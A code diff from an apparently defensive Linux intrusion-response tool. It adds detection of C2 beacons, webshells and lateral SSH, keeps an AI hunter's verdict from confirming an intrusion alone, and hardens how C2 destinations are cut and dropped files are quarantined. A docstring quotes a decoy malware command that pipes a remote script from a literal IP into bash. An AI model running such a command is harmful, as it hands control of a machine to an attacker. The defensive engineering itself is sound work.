@@ -48,10 +48,26 @@ MAX_SIGNALS = 40
 
 ACCESS, EXEC, PERSIST, PRIVESC, EVASION, IMPACT = "access", "exec", "persist", "privesc", "evasion", "impact"
 DISCOVERY = "discovery"   # rc9: explorar la red desde dentro (otra clase: con ejecutar algo de /tmp, ya son dos)
+# Revisión 0.1.2, 02-H4 (OWASP LLM06, NIST AI RMF GOVERN-1.3): la señal del cazador con IA (`ai_hunt`) tomaba la clase
+# de la táctica que ESCRIBÍA el modelo; dos cazas («persistence», «discovery») sobre una cuenta con un acceso adivinado
+# eran dos clases con una grave → intrusión confirmada → contención, decidida por el texto. Ahora es una clase propia,
+# AI, que no cuenta en la regla de las clases, vale una sola señal viva por cuenta (la nueva reemplaza a la vieja) y
+# solo suma puntos a una historia que ya tiene una señal grave determinista. «Sola nunca confirma» lo impone el código.
+AI = "ai"
 _PERSIST_GROUPS = {"cron", "cron_spool", "at_jobs", "anacron", "systemd", "systemd_user", "user_shell_init",
                    "shell_init", "shell_init_rhel", "authorized_keys_users", "authorized_keys_root", "rc_local",
                    "rc_local_rhel", "motd", "udev", "kmod_conf", "ld_preload", "pam", "pam_modules"}
 _PRIVESC_GROUPS = {"sudoers", "sudoers_d", "passwd"}
+# 0.1.2 · cobertura-red (revisión 0.1.2, 06-H2…H12): las clases nuevas (credenciales y mando y control: hasta ahora
+# las tácticas se deducían de unos pocos tipos) y lo que aporta cada hallazgo nuevo a la historia de su cuenta.
+CRED, C2 = "cred", "c2"
+_PERSIST_GROUPS |= {"sshrc", "python_startup", "logrotate", "net_hooks", "pam_env", "boot", "boot_menu", "gitconfig",
+                     "net_ifupdown"}
+_PRIVESC_GROUPS |= {"polkit"}
+# tipo → (clase, fuerza máxima, táctica)
+_COB_RED = {"imds_access": ("cred", 4, "TA0006"), "beacon": ("c2", 3, "TA0011"), "dns_tunnel": ("c2", 3, "TA0011"),
+            "dns_over_https": ("c2", 2, "TA0011"), "ssh_lateral": ("discovery", 3, "TA0008"),
+            "webshell_invoked": ("exec", 4, "TA0002"), "web_script_modified": ("exec", 4, "TA0003")}
 _EVASION_KINDS = {"log_tamper", "audit_blind", "mac_weakened", "firewall_reset", "self_tamper", "self_stopped",
                   "log_injection", "firewall_weakened", "sysctl_weakened"}
 _SEV = {"info": 0, "low": 1, "med": 2, "high": 3, "crit": 4}
@@ -114,12 +130,17 @@ def actor_of(finding: dict) -> tuple[str | None, list[str]]:
     """(cuenta a la que se atribuye el hallazgo, IP de origen que trae). None si no se puede atribuir."""
     kind = finding.get("kind")
     t = finding.get("target") if isinstance(finding.get("target"), dict) else {}
-    if kind in ("login_users", "credential_guessed", "service_login_new"):
+    if kind == "login_users":
+        user, _, ip = str(t.get("user") or "").partition("@")
+        return (user or None), (_verified_origins(user, ip, finding) if user else [])
+    if kind in ("credential_guessed", "service_login_new"):
         user, _, ip = str(t.get("user") or "").partition("@")
         ips = [ip or str(t.get("ip") or "")]
         return (user or None), [i for i in ips if i]
     if kind in ("local_auth_failure", "outbound_sweep", "ai_hunt"):
         return (str(t.get("user") or "") or None), []
+    if kind in _COB_RED and t.get("user"):   # 0.1.2 · cobertura-red: la cuenta que hizo la petición o la conexión
+        return str(t["user"]), ([str(t["ip"])] if kind == "webshell_invoked" and t.get("ip") else [])
     if kind in ("kernel_code_denied", "kernel_code_load") and t.get("user"):   # rc10: la cuenta de la sesión
         return str(t["user"]), []
     if kind == "attack_tool" and t.get("user"):   # la cuenta con la que se entró (loginuid), o la del servicio
@@ -163,6 +184,48 @@ def actor_of(finding: dict) -> tuple[str | None, list[str]]:
         if owner:
             return owner, []
     return None, []
+
+
+def _verified_origins(user: str, ip: str, finding: dict) -> list[str]:
+    """La IP de origen de un acceso nuevo, solo si se puede creer (revisión 0.1.2, 03-H3). Un `login_users` sale de
+    `who` (utmp), y con utempter cualquier usuario con un pty escribe ahí el origen que quiera: la IP del
+    administrador acababa bloqueada sin plazo al confirmarse la intrusión. Vale la que escribió el sshd de root en su
+    unidad (el journal: `access` con `vouched`, revisión S3), o la que el kernel o logind confirman para una sesión viva
+    de esa cuenta desde ESA IP. Si no, ninguna: nunca se sustituye por las demás sesiones de la cuenta (revisión O5:
+    en una cuenta compartida serían las de otras personas); el origen de la intrusión lo da, si se puede, la sesión de
+    sus propios procesos (`note_session_origins`)."""
+    from arx.modules import response, selfnet
+    c = selfnet.canon(ip)
+    for access in (finding.get("access"), (finding.get("target") or {}).get("access")):
+        if c and isinstance(access, dict) and access.get("method") and access.get("vouched") \
+                and selfnet.canon(access.get("origin")) == c:
+            return [c]
+    try:
+        return [c] if c and response.has_live_session(user, c) else []
+    except Exception:  # noqa: BLE001 - sin poder comprobarlo, ninguna IP: la cuenta se contiene igual
+        return []
+
+
+def _session_origins_of(pids: list[int], uid: int | None = None) -> list[str]:
+    """Revisión O5: el origen de los procesos del actor, por SU sesión: su sessionid y loginuid (los pone el kernel)
+    llevan a su sesión de logind, y de ahí a la conexión de su sshd verificado. Lo que no se puede ligar, no se da."""
+    from arx.modules import response
+    out: list[str] = []
+    for pid in pids[:4]:
+        try:
+            ip = response.session_origin_of_pid(pid, uid)
+        except Exception:  # noqa: BLE001
+            ip = None
+        if ip and ip not in out:
+            out.append(ip)
+    return out
+
+
+def _uid_of(user: str) -> int | None:
+    try:
+        return pwd.getpwnam(user).pw_uid
+    except KeyError:
+        return None
 
 
 def privilege(user: str) -> str:
@@ -214,9 +277,8 @@ def signal_of(finding: dict) -> tuple[str, int] | None:
         return EXEC, (sev if _strong_harm(finding) else min(sev, 2))
     if kind in ("fileless_exec", "reverse_shell", "unexpected_exec", "webshell_file", "attack_tool"):
         return EXEC, sev
-    if kind == "ai_hunt":   # rc10: lo que verificó el cazador con IA: su clase, nunca más que grave (35 puntos)
-        cls = str(t.get("cls") or DISCOVERY)
-        return (cls if cls in (ACCESS, EXEC, PERSIST, PRIVESC, EVASION, IMPACT, DISCOVERY) else DISCOVERY), min(sev, 3)
+    if kind == "ai_hunt":   # rc10 + 02-H4 (ia): lo que verificó el cazador con IA tiene su clase propia, nunca más que grave
+        return AI, min(sev, 3)
     if kind == "kernel_code_denied":   # rc10: meter código en el kernel desde una sesión (negado): un rootkit
         return EVASION, 4
     if kind in KERNEL_COVER_KINDS:     # 0.1.2 · cobertura-kernel
@@ -229,6 +291,14 @@ def signal_of(finding: dict) -> tuple[str, int] | None:
         return _KERNEL_COVER_CLASS[kind], sev
     if kind == "kernel_code_load" and sev >= 3:
         return EVASION, 3
+    if kind in _COB_RED:   # 0.1.2 · cobertura-red
+        cls, cap, _tac = _COB_RED[kind]
+        if kind == "imds_access" and (str(t.get("principal") or "").startswith("unit:") or
+                                      (t.get("user") and privilege(str(t["user"])) == "service")):
+            # un SDK de un servicio pide token y credenciales por diseño: débil; confirma solo con algo grave (O4). Ronda
+            # 3: también desde cualquier principal de una cuenta de sistema (cron:www-data con WP-CLI y el SDK de S3)
+            cap = 2
+        return cls, min(sev, cap)
     if kind == "outbound_sweep":   # rc9: explorar la red desde dentro (descubrimiento; con otra clase, una historia);
         return DISCOVERY, sev     # grave solo si fue contra la red interna desde una cuenta que no sirve nada
     if kind == "gate_denied" and t.get("user"):   # B2: intentó ejecutar desde /tmp y el gate se lo negó: es un intento
@@ -284,7 +354,8 @@ def _unambiguous(sig: dict) -> bool:
         (sig["kind"] in ("cryptominer", "fileless_exec") and sig["sev"] >= 4) or \
         (sig["kind"] == "integrity" and sig["cls"] == PERSIST and sig["sev"] >= 4) or \
         (sig["kind"] in ("uid_elevation", "gid_elevation", "disk_wipe", "data_destruction", "memory_access",
-                         "agent_hijack") and sig["sev"] >= 4)   # 0.1.2: root sin razón, la memoria de sshd…
+                         "agent_hijack") and sig["sev"] >= 4) or \
+        (sig["kind"] == "webshell_invoked" and sig["sev"] >= 4)   # 0.1.2: root sin razón, la memoria de sshd, un webshell
 
 
 # ── P0-2: la puntuación de la historia, por tácticas de ATT&CK, sin modelo ───
@@ -298,15 +369,18 @@ def _unambiguous(sig: dict) -> bool:
 TA_ACCESS, TA_EXEC, TA_PERSIST, TA_PRIVESC, TA_STEALTH, TA_IMPAIR = \
     "TA0001", "TA0002", "TA0003", "TA0004", "TA0005", "TA0112"
 TA_CRED, TA_DISCOVERY, TA_C2, TA_EXFIL, TA_IMPACT = "TA0006", "TA0007", "TA0011", "TA0010", "TA0040"
+TA_LATERAL = "TA0008"   # 0.1.2 · cobertura-red: SSH hacia otras máquinas
 TACTIC_NAMES = {TA_ACCESS: "initial access", TA_EXEC: "execution", TA_PERSIST: "persistence",
                 TA_PRIVESC: "privilege escalation", TA_STEALTH: "stealth", TA_IMPAIR: "defense impairment",
                 TA_CRED: "credential access", TA_DISCOVERY: "discovery", TA_C2: "command and control",
-                TA_EXFIL: "exfiltration", TA_IMPACT: "impact"}
+                TA_EXFIL: "exfiltration", TA_IMPACT: "impact", TA_LATERAL: "lateral movement"}
 _TOOL_TACTIC = {"tunnel": TA_C2, "implant": TA_C2, "scanner": TA_DISCOVERY, "privesc_kit": TA_DISCOVERY,
                 "brute": TA_CRED, "cred_theft": TA_CRED, "log_wiper": TA_IMPAIR}
+TA_AI = "AI"   # 02-H4: no es una táctica de ATT&CK; cuenta aparte y nunca alarga la cadena
+TACTIC_NAMES[TA_AI] = "AI hunt"
 _CLS_TACTIC = {ACCESS: TA_ACCESS, EXEC: TA_EXEC, PERSIST: TA_PERSIST, PRIVESC: TA_PRIVESC, EVASION: TA_IMPAIR,
                DISCOVERY: TA_DISCOVERY,
-               IMPACT: TA_IMPACT}
+               IMPACT: TA_IMPACT, AI: TA_AI, CRED: TA_CRED, C2: TA_C2}
 POINTS_ACCESS, POINTS_WEAK, POINTS_SERIOUS, POINTS_CRIT, POINTS_UNAMBIGUOUS = 25, 10, 35, 45, 60
 CHAIN_BONUS = 10
 THRESHOLD = {"user": 60, "service": 60, "admin": 85}
@@ -315,10 +389,14 @@ _ADMIN_NEEDS = {TA_EXEC, TA_C2, TA_IMPACT}
 
 def tactic_of(sig: dict) -> str:
     kind = sig.get("kind")
+    if sig.get("cls") == AI or kind == "ai_hunt":
+        return TA_AI   # la táctica que escribió el modelo no manda (02-H4)
     if sig.get("tactic"):
         return str(sig["tactic"])
     if kind == "attack_tool":
         return _TOOL_TACTIC.get(str(sig.get("category") or ""), TA_EXEC)
+    if kind in _COB_RED:   # 0.1.2 · cobertura-red
+        return _COB_RED[kind][2]
     if kind in ("reverse_shell",):
         return TA_C2
     if kind in ("sensitive_denied", "memory_access", "agent_hijack"):   # 0.1.2: memoria y agentes, credenciales
@@ -349,13 +427,25 @@ def score(signals: list[dict]) -> tuple[int, dict[str, int]]:
     for sig in signals:
         t = tactic_of(sig)
         by[t] = max(by.get(t, 0), points(sig))
-    serious = [t for t, p in by.items() if p >= POINTS_SERIOUS and t != TA_ACCESS]
+    serious = [t for t, p in by.items() if p >= POINTS_SERIOUS and t not in (TA_ACCESS, TA_AI)]
     return sum(by.values()) + CHAIN_BONUS * max(0, len(serious) - 1), by
+
+
+def _deterministic(signals: list[dict]) -> list[dict]:
+    """Las señales de las reglas (sin la del cazador con IA)."""
+    return [s for s in signals if s.get("cls") != AI and s.get("kind") != "ai_hunt"]
+
+
+def _serious_deterministic(signals: list[dict]) -> bool:
+    """02-H4: ¿hay una señal grave de las reglas que no sea un acceso? Sin ella, lo que diga la IA no suma."""
+    return any(int(s.get("sev") or 0) >= 3 and s.get("cls") != ACCESS for s in _deterministic(signals))
 
 
 def _by_classes(signals: list[dict], priv: str) -> bool:
     """La regla de las clases (rc5): dos clases con una grave que no sea el acceso, o algo inequívoco; para quien
-    administra, tres clases con ejecución o impacto, o lo inequívoco y otra clase."""
+    administra, tres clases con ejecución o impacto, o lo inequívoco y otra clase. Solo con señales de las reglas:
+    la del cazador con IA no es una clase (02-H4)."""
+    signals = _deterministic(signals)
     classes = {s["cls"] for s in signals}
     serious = {s["cls"] for s in signals if s["sev"] >= 3 and s["cls"] != ACCESS}
     if priv == "admin":
@@ -370,11 +460,16 @@ def confirmed(signals: list[dict], priv: str) -> bool:
     escáneres, o un sudo fallido y una lectura denegada, no son una historia): para eso hace falta algo inequívoco."""
     if priv in ("root", "unknown") or not signals:
         return False
-    if _by_classes(signals, priv):
+    det = _deterministic(signals)
+    if not det:
+        return False   # 02-H4: el cazador solo nunca confirma
+    if _by_classes(det, priv):
         return True
-    if len({s["cls"] for s in signals}) < 2:
+    if len({s["cls"] for s in det}) < 2:
         return False
-    total, by = score(signals)
+    # 02-H4: los puntos de la IA solo cuentan sobre una historia con una señal grave de las reglas, y nunca para el
+    # umbral de una cuenta de administración (revisor de seguridad: acceso + grave + cazador = 95 ≥ 85)
+    total, by = score(signals if _serious_deterministic(det) and priv != "admin" else det)
     if priv == "admin":
         return total >= THRESHOLD["admin"] and any(by.get(t, 0) >= POINTS_SERIOUS for t in _ADMIN_NEEDS)
     return total >= THRESHOLD.get(priv, THRESHOLD["user"])
@@ -462,7 +557,7 @@ def graph(user: str, actor: dict) -> dict:
             rel = "tried to read" if fi.get("kind") == "sensitive_denied" else "changed"
             edges.append((prev or acc, node(f"file:{path}", "file", str(path), "kernel" if fi.get("kind") != "integrity"
                                            else "hash", tactics=[tac]), rel))
-        if t.get("ip") and fi.get("kind") in ("reverse_shell", "exfiltration", "attack_tool"):
+        if t.get("ip") and fi.get("kind") in ("reverse_shell", "exfiltration", "attack_tool", "beacon", "imds_access"):
             dest = f"{t.get('ip')}:{t.get('port')}" if t.get("port") else str(t.get("ip"))
             edges.append((prev or acc, node(f"conn:{dest}", "connection", dest, "kernel", tactics=[tac]), "connected to"))
     return {"nodes": list(nodes.values()), "edges": [{"from": a, "to": b, "rel": r} for a, b, r in edges]}
@@ -632,6 +727,8 @@ def note(findings: list[dict], now: datetime | None = None, d: dict | None = Non
         if (now - at).total_seconds() > WINDOW_S:
             continue
         a = d["actors"].setdefault(user, {"signals": [], "ips": []})
+        if sig[0] == AI:   # 02-H4: una sola señal viva del cazador por cuenta: la nueva reemplaza, no acumula
+            a["signals"] = [x for x in a["signals"] if x.get("cls") != AI and x.get("kind") != "ai_hunt"]
         chain = _proc_chain(_recorded_pids(t)) if sig[0] in (EXEC, IMPACT) or f.get("kind") in (
             "attack_tool", "reverse_shell", "fileless_exec", "sensitive_denied") else []
         a["signals"].append({"cls": sig[0], "sev": sig[1], "kind": f.get("kind"), "fp": fp, "at": at.isoformat(),
@@ -648,7 +745,7 @@ def note(findings: list[dict], now: datetime | None = None, d: dict | None = Non
                                                              "ip", "port", "births", "start", "category",
                                                              "internal")}}})
         seen[fp] = a["signals"][-1]
-        for ip in ips:
+        for ip in ips + _session_origins_of(_recorded_pids(t), _uid_of(user)):
             if ip and ip not in a["ips"]:
                 a["ips"].append(ip)
     _prune(d, now)
@@ -713,9 +810,8 @@ def _end(fi: dict, user: str | None = None) -> str | None:
     parts = [tr("{n} process(es) of {exe} ended", n=killed, exe=exe)] if killed else []
     if exe.startswith("/") and not response.shared_exe(exe) and _actor_owns_dropper(exe, user):
         q = response.quarantine_file(exe, bfp=f"intrusion:{user}")   # de esta intrusión (el informe a la red)
-        if q:
-            parts.append(tr("{exe} moved to quarantine (arx restore {q} puts it back)", exe=exe,
-                            q=os.path.basename(q)))
+        if q:   # lo que de verdad pasó: movido, neutralizado en su sitio o solo copiado (revisión de la pista)
+            parts.append(response.kept_text(q, exe))
     return " · ".join(parts) or None
 
 
@@ -742,7 +838,12 @@ C2_SKIP_PORTS = {53, 123, 853}       # DNS, NTP, DNS sobre TLS: los de todos
 C2_MAX = 16
 SWEEP_MAX = 4000
 SWEEP_DEPTH = 5
-SWEEP_FILE_MAX = 256 * 1024 * 1024
+# Revisión 0.1.2, 03-H11: el barrido de lo que dejó una cuenta contenida copiaba hasta SWEEP_MAX ficheros de hasta
+# 256 MiB (4000 dispersos con +x en /tmp eran 1 TB de evidencia). Ahora cada fichero con el tope del vault, y como mucho
+# SWEEP_KEEP_MAX por contención y lo que quepa en su cuota: lo demás se queda en su sitio y se dice cuál (la cuenta ya
+# está bloqueada y sus procesos terminados; moverlo sin copia sería irreversible).
+SWEEP_KEEP_MAX = 256
+SWEEP_HASH_CPU_S = 60.0   # tercera ronda (O-N8): el sha256 entero de lo barrido, como mucho esto de CPU en total
 
 
 def _since(actor: dict) -> float:
@@ -762,7 +863,9 @@ ARTIFACT_MAX = 64 * 1024
 def _artifact_c2(user: str) -> list[tuple[str, int]]:
     """Las direcciones IP literales que nombran los scripts y el crontab que dejó la cuenta (señuelo: `.c` hace
     `curl -s 195.24.237.240/.x/black3 | bash`): un malware nombra a su C2. Solo IP literales, nunca nombres (un
-    script puede citar github.com, que es de todos)."""
+    script puede citar github.com, que es de todos). Revisión 0.1.2, 03-H5: lo que alguien ESCRIBE en un fichero no
+    elige qué se corta (un `/tmp/u.sh` con las IP de Telegram, de la IA y del espejo dejaba al servidor sin alertas ni
+    actualizaciones): esto va al informe; se corta solo lo que el kernel vio salir de la cuenta."""
     import stat as _stat
     try:
         uid = pwd.getpwnam(user).pw_uid
@@ -802,36 +905,120 @@ def _artifact_c2(user: str) -> list[tuple[str, int]]:
     return out[:C2_MAX]
 
 
+# Las señales cuyo destino (ip, puerto) lo vio el kernel salir de un proceso del actor (sus sockets en /proc/net): una
+# reverse shell, un minero conectado a su pool, un contacto con un C2 conocido. Lo demás (una línea de log) no.
+_KERNEL_SEEN_KINDS = frozenset({"reverse_shell", "cryptominer", "c2_contact", "attack_tool", "fileless_exec"})
+# …y las que prueban que ese destino es un C2 (sin plazo hasta que decida una persona); lo demás, C2_OBSERVED_TTL_MIN
+C2_EVIDENCE_KINDS = frozenset({"reverse_shell", "cryptominer", "c2_contact", "intel_ip"})
+C2_OBSERVED_TTL_MIN = 24 * 60
+
+
+def _vaccinated(ip: str) -> bool:
+    """¿Lo nombra una vacuna vigente? (lo ha visto atacar otro Arx y ASL lo revisó)"""
+    try:
+        from arx.modules import vaccines
+        return bool(vaccines._vaccine_for_ip(ip, vaccines._active()))
+    except Exception:  # noqa: BLE001
+        return False
+
+
+def _live_destinations(uid: int) -> list[tuple[str, int]]:
+    """Los destinos de las conexiones salientes que la cuenta tiene AHORA abiertas (los sockets del kernel con su
+    dueño): lo que netnew aún no recuerda (Arx recién arrancado, NFLOG sin cargar)."""
+    from arx.modules import recon, response, selfnet
+    out = []
+    try:
+        listening = {int(str(p.get("local") or "").rsplit(":", 1)[-1]) for p in recon.collect_ports()
+                     if str(p.get("local") or "").rsplit(":", 1)[-1].isdigit()}
+        conns = recon.connection_owners()
+    except Exception:  # noqa: BLE001
+        return out
+    for c in conns:
+        pid = c.get("pid")
+        if c.get("state") not in ("ESTABLISHED", "SYN_SENT") or not isinstance(pid, int) \
+                or c.get("local_port") in listening or response._proc_uid(pid) != uid:
+            continue
+        ip = selfnet.canon(c.get("remote_ip"))
+        if ip and isinstance(c.get("remote_port"), int):
+            out.append((ip, c["remote_port"]))
+    return out
+
+
 def _cut_c2(user: str, actor: dict, extra: list | None = None) -> list[str]:
-    """Los destinos externos de la cuenta, cortados en salida (solo los suyos: lo compartido con otras cuentas, no)."""
+    """Los destinos externos de la cuenta, cortados en salida. Revisión 0.1.2, 03-H5: solo los que el KERNEL vio salir
+    de la cuenta (la memoria de conexiones nuevas de netnew, sus sockets abiertos ahora y los que traían sus señales
+    de red); los que solo aparecen escritos en sus ficheros (`extra`) van al informe. Nunca lo intocable (selfnet) ni
+    lo que otra cuenta o un servicio del sistema también usa (`response.c2_keep_reason`)."""
     import ipaddress
 
-    from arx.modules import netnew, response
+    from arx.modules import netnew, response, selfnet
     try:
         uid = pwd.getpwnam(user).pw_uid
     except KeyError:
         return []
     since = _since(actor)
-    dests = list(netnew.destinations(uid, since)) + list(extra or [])
+    # los procesos de sus señales (y, en cut_c2, sus descendientes): lo que comparte socket con ellos es suyo aunque
+    # corra con otro programa (revisión de la pista: un webshell dentro de php-fpm.service)
+    actor_pids = sorted({p for s in actor.get("signals") or [] for p in _recorded_pids((s.get("finding") or {})
+                                                                                         .get("target") or {})})
+    seen_by_kernel = list(netnew.destinations(uid, since)) + _live_destinations(uid)
+    evidence: set = set()   # revisión S5: lo que es un C2 con pruebas (no solo «la cuenta habló con él»)
     for s in actor.get("signals") or []:   # lo que ya traía una señal (una reverse shell, una conexión de minero)
-        t = (s.get("finding") or {}).get("target") or {}
-        if t.get("ip") and isinstance(t.get("port"), int) and (s.get("finding") or {}).get("kind") != "auth_bruteforce":
-            dests.append((str(t["ip"]), t["port"]))
-    out, seen = [], set()
-    for ip, port in dests:
-        if (ip, port) in seen or port in C2_SKIP_PORTS or len(seen) >= C2_MAX:
+        fi = s.get("finding") or {}
+        t = fi.get("target") or {}
+        if t.get("ip") and isinstance(t.get("port"), int) and fi.get("kind") in _KERNEL_SEEN_KINDS:
+            seen_by_kernel.append((str(t["ip"]), t["port"]))
+            if fi.get("kind") in C2_EVIDENCE_KINDS:
+                evidence.add((selfnet.canon(t["ip"]), t["port"]))
+    window = min(since, time.time() - netnew.KEEP_S)   # revisión S5: lo que otra cuenta usó en todo lo que se recuerda
+    service = privilege(user) == "service"
+    usual = []
+    out, seen, pairs = [], set(), []
+    for ip, port in seen_by_kernel:
+        ip = selfnet.canon(ip)
+        if ip is None or (ip, port) in seen or port in C2_SKIP_PORTS:
             continue
         seen.add((ip, port))
-        try:
-            if not ipaddress.ip_address(ip).is_global:
+        pairs.append((ip, port, (ip, port) in evidence or _vaccinated(ip)))
+    # verificación final A: primero lo que tiene prueba de C2 (la reverse shell, el pool, lo vacunado), y el tope cuenta
+    # solo los intentos de corte: dieciséis pares cualesquiera (o privados, o compartidos) ya no dejan el C2 probado sin
+    # procesar
+    pairs.sort(key=lambda p: not p[2])
+    attempts = 0
+    for ip, port, proven in pairs:
+        if attempts >= C2_MAX:
+            break
+        if not ipaddress.ip_address(ip).is_global or netnew.shared(ip, port, uid, window):
+            continue   # lo que también usa otra cuenta (un espejo, un DNS) ni se intenta; cut_c2 mira además los sockets
+        # sin plazo solo un C2 con pruebas: el canal de una reverse shell, el pool de un minero, un C2 conocido o una
+        # dirección de una vacuna. Que la nombren sus ficheros no basta: el atacante controla el fichero y la conexión
+        # (verificación S-S5). Lo demás que vio el kernel se corta con plazo, y nunca lo que la cuenta ya usaba antes
+        # de la primera señal (su SMTP, su pasarela de pago, su S3); en una cuenta de servicio, solo si lo tiene un
+        # proceso del propio actor (verificación O-N2)
+        if not proven:
+            first = netnew.first_seen(uid, ip, port)
+            if (first is not None and first < since) or (service and not response.flow_of_actor(ip, port, actor_pids)):
+                usual.append((ip, port))
                 continue
-        except ValueError:
-            continue
-        if netnew.shared(ip, port, uid, since):
-            continue
-        done = response.cut_c2(ip, port, user)
+        attempts += 1
+        # verificación final B: el comienzo del ataque para ESE destino (la primera señal o la primera vez que la cuenta
+        # habló con él), como en la reverse shell: con _since(actor), un C2 con el que la cuenta ya había hablado antes
+        # de la primera señal pasaba por «de la aplicación» en un worker hermano y no se cortaba
+        done = response.cut_c2(ip, port, user, ttl_min=None if proven else C2_OBSERVED_TTL_MIN, uid=uid,
+                               since=response.attack_since(uid, ip, port) or since, pids=actor_pids, proven=proven)
         if done:
             out.append(done)
+    if usual:
+        out.append(tr("destinations it already used before the first signal, or that no process of the attacker holds, "
+                      "not cut (for your review): {list}", list=", ".join(f"{ip}:{port}" for ip, port in usual[:C2_MAX])))
+    named = []
+    for ip, port in extra or []:
+        c = selfnet.canon(ip)
+        if c and (c, port) not in seen and ipaddress.ip_address(c).is_global and (c, port) not in named:
+            named.append((c, port))
+    if named:
+        out.append(tr("addresses named in the files it left, not cut (the kernel never saw it connect to them; for "
+                      "your review): {list}", list=", ".join(f"{ip}:{port}" for ip, port in named[:C2_MAX])))
     return out
 
 
@@ -839,17 +1026,23 @@ def _looks_executable(path: str, st) -> bool:
     import stat as _stat
     if st.st_mode & (_stat.S_IXUSR | _stat.S_IXGRP | _stat.S_IXOTH):
         return True
-    try:
-        with open(path, "rb") as f:
-            head = f.read(4)
-    except OSError:
+    # 03-H4: entre el lstat y la lectura, el atacante cambia el fichero por un FIFO (el `open()` esperaba para siempre)
+    # o un directorio del camino por un enlace a /dev: se lee sin abrir lo que no sea un fichero regular
+    from arx.modules import safepath
+    got = safepath.read_regular(path, 4, expect=(st.st_dev, st.st_ino))
+    if got is None:
         return False
+    head = got[0]
     return head == b"\x7fELF" or head[:2] == b"#!"
 
 
-def _sweep_drops(user: str) -> list[str]:
+def _sweep_drops(user: str, ran=()) -> list[str]:
     """Los ejecutables y scripts que la cuenta contenida dejó en /tmp, /var/tmp y /dev/shm, a la cuarentena (los que no
-    llegaron a correr también: `/dev/shm/gogu` en el señuelo). Solo lo suyo, con un enlace y sin seguir enlaces."""
+    llegaron a correr también: `/dev/shm/gogu` en el señuelo). Solo lo suyo, con un enlace y sin seguir enlaces.
+
+    Revisión de la pista 0.1.2: primero lo que se llegó a ejecutar (`ran`), después el resto: 256 «ejecutables»
+    diminutos ya no agotan el cupo de copias antes que el dropper de verdad. Lo que pasa del cupo, del tope por fichero
+    o de la cuota no se deja vivo: se neutraliza en su sitio, con su hash (`arx restore` lo devuelve)."""
     import stat as _stat
 
     from arx.modules import response
@@ -857,7 +1050,7 @@ def _sweep_drops(user: str) -> list[str]:
         uid = pwd.getpwnam(user).pw_uid
     except KeyError:
         return []
-    moved, seen = [], 0
+    found, seen = [], 0
     for base in _WRITABLE_PLACES:
         base = base.rstrip("/")
         for dirpath, dirnames, files in os.walk(base, followlinks=False):
@@ -872,17 +1065,45 @@ def _sweep_drops(user: str) -> list[str]:
                     st = os.lstat(path)
                 except OSError:
                     continue
-                if not _stat.S_ISREG(st.st_mode) or st.st_uid != uid or st.st_nlink != 1 or st.st_size > SWEEP_FILE_MAX:
+                if not _stat.S_ISREG(st.st_mode) or st.st_uid != uid or st.st_nlink != 1:
                     continue
                 if not _looks_executable(path, st) or response.shared_exe(path) or not _actor_owns_dropper(path, user):
                     continue
-                q = response.quarantine_file(path)
-                if q:
-                    moved.append(path)
-    if not moved:
-        return []
-    return [tr("{n} file(s) it left in shared places moved to quarantine: {paths}", n=len(moved),
-               paths=", ".join(moved[:6]) + (" …" if len(moved) > 6 else ""))]
+                found.append(path)
+    ran = set(ran or ())
+    found.sort(key=lambda p: (p not in ran, p))
+    half = response._vault_limits()[0] // 2
+    t0 = time.process_time()
+    moved, neutralized, failed, copies = [], [], [], 0
+    for path in found:
+        # el barrido, como mucho hasta la mitad de la cuota: lo demás queda para la persistencia (tercera ronda, O-N1)
+        # y el sha256 entero de todo lo barrido, con su propio tope de CPU (tercera ronda, O-N8)
+        left = max(0.0, SWEEP_HASH_CPU_S - (time.process_time() - t0))
+        q = response.quarantine_file(path, no_copy=copies >= SWEEP_KEEP_MAX or response.vault_usage() >= half,
+                                     hash_budget=min(response.HASH_CPU_S, left))
+        how = getattr(q, "how", "moved") if q else None
+        if how in ("moved", "link"):
+            moved.append(path)
+            copies += 1
+        elif how in ("neutralized", "renamed"):
+            neutralized.append(path)
+        else:
+            failed.append(path)
+    out = []
+    if moved:
+        out.append(tr("{n} file(s) it left in shared places moved to quarantine: {paths}", n=len(moved),
+                      paths=", ".join(moved[:6]) + (" …" if len(moved) > 6 else "")))
+    if neutralized:
+        out.append(tr("{n} file(s) it left did not fit in the vault and were neutralized (no permissions and owned by "
+                      "root; renamed or with that name removed where needed; their hash is kept and arx restore gives "
+                      "them back): {paths}", n=len(neutralized),
+                      paths=", ".join(neutralized[:6]) + (" …" if len(neutralized) > 6 else "")))
+    if failed:
+        out.append(tr("{n} file(s) it left could NOT be removed nor neutralized (they changed, or are root's with other "
+                      "names): {paths}", n=len(failed), paths=", ".join(failed[:6]) + (" …" if len(failed) > 6 else "")))
+        response.record({"kind": "evidence_hash_only", "sev": "high", "detail": tr("files left by {user}", user=user),
+                         "result": failed[:50]})
+    return out
 
 
 _CRON_SPOOLS = ("/var/spool/cron/crontabs", "/var/spool/cron")
@@ -906,8 +1127,10 @@ def _drop_jobs(user: str) -> list[str]:
             st = os.lstat(path)
         except OSError:
             continue
-        if _stat.S_ISREG(st.st_mode) and response.quarantine_file(path):
-            out.append(tr("its crontab ({p}) moved to quarantine", p=path))
+        q = response.quarantine_file(path, persistence=True) if _stat.S_ISREG(st.st_mode) else None
+        if q and getattr(q, "how", "moved") != "copy":
+            out.append(tr("its crontab ({p}) moved to quarantine", p=path) if getattr(q, "how", "moved") == "moved"
+                       else response.kept_text(q, path))
     for spool in _AT_SPOOLS:
         try:
             names = os.listdir(spool)
@@ -921,7 +1144,8 @@ def _drop_jobs(user: str) -> list[str]:
             except OSError:
                 continue
             if _stat.S_ISREG(st.st_mode) and st.st_uid == uid and not name.startswith(".") \
-                    and response.quarantine_file(path):
+                    and (q := response.quarantine_file(path, persistence=True)) \
+                    and getattr(q, "how", "moved") in ("moved", "neutralized", "renamed"):
                 n += 1
         if n:
             out.append(tr("{n} at job(s) moved to quarantine", n=n))
@@ -991,7 +1215,8 @@ def contain(user: str, actor: dict, cfg: dict | None, enforce: bool) -> dict:
     rep["done"] += _cut_c2(user, actor, _artifact_c2(user))
     # todo lo que dejó: sus ejecutables en los sitios compartidos (aunque no se hayan visto correr), y su crontab, sus
     # trabajos at y su linger aunque no haya un hallazgo propio de ellos
-    rep["done"] += _sweep_drops(user) + _drop_jobs(user)
+    ran = {str(((s.get("finding") or {}).get("target") or {}).get("exe") or "") for s in actor.get("signals") or []}
+    rep["done"] += _sweep_drops(user, ran) + _drop_jobs(user)
     # la persistencia: lo plantado a la cuarentena, lo cambiado de vuelta desde la bóveda
     for s in actor["signals"]:
         fi = s.get("finding") or {}
